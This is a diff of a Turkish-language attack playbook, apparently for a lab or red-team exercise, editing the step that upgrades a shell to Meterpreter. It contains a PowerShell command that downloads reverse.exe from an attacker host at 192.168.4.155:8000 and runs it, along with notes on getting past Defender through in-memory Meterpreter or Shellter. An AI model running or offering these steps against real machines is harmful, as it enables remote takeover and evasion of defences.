@@ -88,10 +88,13 @@ Kurban açınca → makro → gizli PowerShell saldırgana bağlanır → **Init
 ---
 
 ## 5.6 — Meterpreter'a yükseltme   · Installation + C2 · T1105
-Artık Defender kapalı kurbanda (mevcut shell'den) reverse.exe indir + çalıştır:
+Mevcut shell'den reverse.exe indir + çalıştır. **Not:** payload'lar **:8000**'de servis ediliyor
+(port 80'i GoPhish phishing sunucusu kullanıyor). ⚠️ Defender + Tamper Protection AÇIK olduğu için
+ham `reverse.exe` yakalanabilir (bkz. `TROUBLESHOOTING #L3`) → canlı testte görürüz; gerekirse
+in-memory PowerShell Meterpreter / Shellter'a döneriz.
 ```powershell
-Invoke-WebRequest -Uri "http://192.168.4.155/reverse.exe" -OutFile reverse.exe
-.\reverse.exe
+Invoke-WebRequest -Uri "http://192.168.4.155:8000/reverse.exe" -OutFile $env:TEMP\reverse.exe
+Start-Process $env:TEMP\reverse.exe
 ```
 Kali'deki 5.1 dinleyicisinde `meterpreter >` açılır, AutoRunScript ile `notepad.exe`'ye taşınır:
 ```
